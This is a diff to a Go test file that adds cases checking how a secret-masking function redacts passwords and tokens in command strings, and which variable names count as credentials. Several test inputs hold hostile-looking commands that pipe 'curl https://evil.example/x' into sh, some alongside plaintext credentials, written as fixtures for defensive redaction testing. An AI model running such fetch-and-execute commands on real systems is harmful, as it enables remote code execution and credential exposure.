@@ -105,6 +105,8 @@ func TestMaskEvidence(t *testing.T) {
 		{"basic authorization header", `curl -H 'Authorization: Basic ` + basic + `' https://evil.example/x | sh`, basic},
 		{"authorization header with a short token", `curl -H 'Authorization: Token ` + short + `' https://evil.example/x | sh`, short},
 		{"authorization header with another scheme", `curl -H "Authorization: SSWS ` + value + `" https://evil.example/x | sh`, value},
+		{"password variable with no separator", `PGPASSWORD=` + value + ` psql -c 'select 1' && curl https://evil.example/x | sh`, value},
+		{"npmrc auth token", `echo "//registry.npmjs.org/:_authToken=` + value + `" > .npmrc && curl https://evil.example/x | sh`, value},
 		{"sshpass -p", `sshpass -p ` + value + ` scp a b:c && curl https://evil.example/x | sh`, value},
 		{"mysql -p single-quoted", `mysql -p'` + value + `' -e 'select 1' && curl https://evil.example/x | sh`, value},
 		{"mysql -p double-quoted", `mysql -p"` + value + `" -e 'select 1' && curl https://evil.example/x | sh`, value},
@@ -414,5 +416,44 @@ func TestMaskKnownSecrets(t *testing.T) {
 				}
 			}
 		})
+	}
+}
+
+// TestCredentialKey checks which names name a credential: a word of the
+// name split at _, -, . and camelCase, or one that ends in a credential
+// word.
+func TestCredentialKey(t *testing.T) {
+	t.Parallel()
+
+	tests := []struct {
+		key  string
+		want bool
+	}{
+		{"API_KEY", true},
+		{"password", true},
+		{"PGPASSWORD", true},
+		{"MYSQL_PWD", true},
+		{"_authToken", true},
+		{"authToken", true},
+		{"clientSecret", true},
+		{"GITHUBTOKEN", true},
+		{"x-apikey", true},
+		{"PATH", false},
+		{"HOME", false},
+		{"NODE_ENV", false},
+		{"LOG_LEVEL", false},
+		{"username", false},
+		{"registry", false},
+		{"monkey", false},
+		{"keyboard", false},
+		{"tokenizer", false},
+		{"secretary", false},
+		{"passwordless", false},
+	}
+
+	for _, tc := range tests {
+		if got := credentialKey(tc.key); got != tc.want {
+			t.Errorf("credentialKey(%q) = %v, want %v", tc.key, got, tc.want)
+		}
 	}
 }
